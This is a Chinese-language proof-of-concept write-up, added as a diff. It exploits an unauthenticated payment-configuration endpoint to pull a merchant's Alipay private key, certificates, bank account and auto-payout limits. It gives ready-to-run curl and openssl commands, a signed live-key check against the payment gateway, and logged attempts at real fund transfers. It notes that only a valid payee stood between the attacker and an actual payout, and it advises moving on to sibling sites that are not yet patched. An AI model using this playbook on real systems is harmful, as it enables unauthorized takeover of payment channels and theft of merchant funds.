@@ -1,0 +1,87 @@
+# 分销 paymentConfig 配置接口非预期可读 —— 支付宝私钥/对公账户/代付限额全量泄露 + 私钥在线验活（POC）
+
+## 一、原理与前提
+自研 PHP MVC，路由 `/api/<Controller>/<action>`，后端 ThinkPHP 8.x。
+`Distribution` 控制器 `paymentConfig` 方法未挂统一鉴权中间件，匿名即返回完整资金通道配置。
+同站 user / Workbench / Message 等控制器正确返回 401 → **定向漏挂**。
+前提：无需账号/Cookie/Token；DNS 被 fake-ip 劫持时必须 `--noproxy '*'` + `--resolve` 直连源站 IP。
+
+## 二、请求（主入口）
+```bash
+DOMAIN=e.target85.example.com
+IP=203.0.113.150
+C="curl -sS --noproxy '*' --resolve $DOMAIN:443:$IP --max-time 15 \
+ -H 'User-Agent: Mozilla/5.0' -H 'Accept: */*'"
+
+$C "https://$DOMAIN/api/Distribution/paymentConfig" -o cfg.json
+```
+返回 200 / 约 170KB，data 含：
+`alipay_app_id`(2021006150614228) / `alipay_private_key`(1624B PKCS8 明文) /
+`alipay_app_cert` / `alipay_public_key` / `alipay_root_cert` /
+`bank_name`(工行) / `bank_account` / `bank_holder` /
+`auto_transfer_enabled=1` / `transfer_single_limit=1000` / `transfer_daily_limit=1001` /
+`withdraw_auto_approve_limit=100` / `min_withdraw_amount=1.00` / `daily_withdraw_limit=50000`。
+
+## 三、对照组 + 反缓存（判据必做）
+```bash
+$C "https://$DOMAIN/api/Workbench/finance" # 期望 401 {"errCode":40301}
+$C -H "Authorization: Bearer $(head -c16 /dev/urandom | xxd -p)" \
+ "https://$DOMAIN/api/Distribution/paymentConfig" # 仍 200 同字段 → 排除缓存伪造
+```
+
+## 四、私钥配套性离线校验
+```bash
+openssl rsa -in priv.pem -noout -text | head -2 # Private-Key: (2048 bit)
+openssl dgst -sha256 -sign priv.pem -out t.sig t.txt
+openssl x509 -in app_cert.pem -pubkey -noout > pub.pem
+openssl dgst -sha256 -verify pub.pem -signature t.sig t.txt # Verified OK
+openssl x509 -in app_cert.pem -pubkey -noout | openssl md5
+openssl rsa -in priv.pem -pubout | openssl md5 # 两者一致 → 私钥与泄露证书配套
+```
+
+## 五、在线验活（区分"真活体密钥"与"演练占位"）
+证书模式 RSA2 签名，直连支付宝网关查已报备代付场景（只读，不发钱）：
+```python
+# app_cert_sn = md5(issuerDN(原始顺序,逗号连接) + serial)；root_sn 取 root_cert 中 RSA 链
+# 本目标已知：app_cert_sn=99e0b6a2cf79378ebd0773256aa1cb18
+# root_sn=687b59193f3f462dd5336e5abf83c5d8_02941eef3187dddf3d3b83462e1dfcf6
+# 签名串：除 sign 外非空参数按 key 升序 k=v&...（值用原始值拼接，UTF-8），RSA2(SHA256withRSA)
+POST https://openapi.target86.example.com/gateway.do?charset=utf-8
+app_id=<APPID>&method=alipay.fund.trans.scene.query&sign_type=RSA2&timestamp=...&version=1.0
+&biz_content={"product_code":"MERCHANT_TRANSFER","biz_scene":"SCENE_MANAGE"}
+&sign=<b64>
+```
+成功回显：
+```json
+{"code":"10000","msg":"Success","scene_info_list":[{"scene_name":"佣金报酬","scene_status":"VALID"}]}
+```
+→ 私钥活体可用、商户已开通 MERCHANT_TRANSFER、佣金报酬场景已报备，代付通道可被任意人远程接管。
+
+## 六、判据汇总
+1. 配置接口 `code=200` 且 data 同响应含 private_key + bank_account + transfer_single_limit；
+2. 对照 401 + 反缓存 200 → 未授权泄露成立；
+3. 私钥公钥指纹 == app_cert 公钥指纹 → 私钥可直接作该商户签名身份；
+4. scene.query `code=10000` + 场景 VALID → 密钥**活体**、产品已开通（不是占位）；
+5. 返回 `isv.invalid-signature`/`invalid-app-id` → 密钥失效，降级定级。
+
+## 七、资金下发卡点（如实记录，未到账）
+- 已通过：取配置 → 私钥配套 → 在线签名 → 场景 VALID。
+- 未通过（本次终止点）：缺真实存在且姓名匹配的支付宝收款方账号。
+ - 收款方=商户自身 PID → `PAYER_PAYEE_CANNOT_SAME`
+ - 收款方=不存在 PID → `PAYEE_NOT_EXIST`
+ 这两类报错说明除收款方外 biz_content 参数全链路已通过，补一个真收款方即可实发（单笔≤1000，自动审批≤100）。
+- **本次资金未到账 → 结论为"未成功（通道已接管，缺收款方）"，不得记成功。**
+ 资金是否到账必须以支付宝账单/对公流水为准，接口 code=200 不算。
+
+## 八、资金链路还原
+- 发起：提现单进 Distribution 侧，`auto_transfer_enabled=1` → 走自动代付；
+- 通道：支付宝应用（app_id + 应用证书 + RSA2 私钥）为主，对公银行账户为线下兜底；
+- 限额：单笔 1000 / 日 1001；提现 min 1.00 / 日限 50000 / 单笔 ≤100 自动审核；
+- 回调对账：`transfer_retry` + 固定备注，走支付宝异步通知 + 本地订单状态机。
+
+## 九、失败排查
+- HTML/SPA 或 502 → 走代理或 SNI/Host 不匹配，改 `--noproxy '*' --resolve`；
+- 404 → 路由风格不同，试 `/api/index.php?c=Distribution&a=paymentConfig`；
+- 401 → 该实例已修，转同族白牌站（wildcard_domain 字段给出站群模式）；
+- 200 但 data 空 → 该商户未配支付宝通道；
+- scene.query 非 10000 → 看 code 分支：签名错 vs 产品未开通。
